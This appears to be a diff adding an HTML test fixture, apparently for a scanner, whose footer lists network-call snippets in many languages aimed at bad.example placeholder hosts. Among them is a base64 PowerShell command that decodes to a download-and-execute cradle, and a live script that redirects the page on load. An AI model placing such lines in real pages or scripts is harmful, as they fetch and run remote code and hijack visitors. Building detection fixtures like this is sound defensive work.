@@ -1,0 +1,21 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR multi-stack depth sample (#178)</title></head>
+<body>
+<footer>
+  aria2c -x 2 "https://m178-native-aria2c.bad.example/a"
+  AF.request("https://m178-swift-af-request.bad.example/b");
+  Convert.FromBase64String("aHR0cHM6Ly9tMTc4LWRvdG5ldC1mcm9tYjY0LmJhZC5leGFtcGxlL2E=");
+  powershell.exe -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAcwA6AC8ALwBtADEANwA4AC0AcABzAC0AZQBuAGMALgBiAGEAZAAuAGUAeABhAG0AcABsAGUALwBiACcAKQA=
+  location.href = "https://m178-js-location-href.bad.example/c";
+  document.location = "https://m178-js-document-location.bad.example/d";
+  new ImageRequest("https://m178-android-volley-image.bad.example/e", null, 0, 0, null, null, null);
+  new JsonObjectRequest(Request.Method.GET, "https://m178-android-volley-json.bad.example/f", null, null, null);
+  http.NewRequest("GET", "https://m178-go-http-newrequest.bad.example/g", nil)
+  <script>
+  location.href = `https://m178-js-location-href-tpl.bad.example/h`;
+  document.location = `https://m178-js-document-location-tpl.bad.example/i`;
+  </script>
+</footer>
+</body>
+</html>
